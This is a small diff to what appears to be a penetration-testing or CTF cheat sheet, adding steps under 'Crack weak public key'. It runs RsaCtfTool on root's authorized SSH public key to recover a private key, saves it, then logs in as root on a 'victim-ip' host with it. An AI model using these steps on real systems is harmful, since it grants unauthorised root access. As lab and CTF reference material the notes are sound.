@@ -13,4 +13,5 @@
 
 ## Crack weak public key
 * https://github.com/lethanhtung01011980/RsaCtfTool
-* `RsaCtfTool.py --publickey ./rootauthorizedsshkey.pub --private`
+* `RsaCtfTool.py --publickey ./rootauthorizedsshkey.pub --private > root.key`
+* ssh root@victim-ip -i root.key
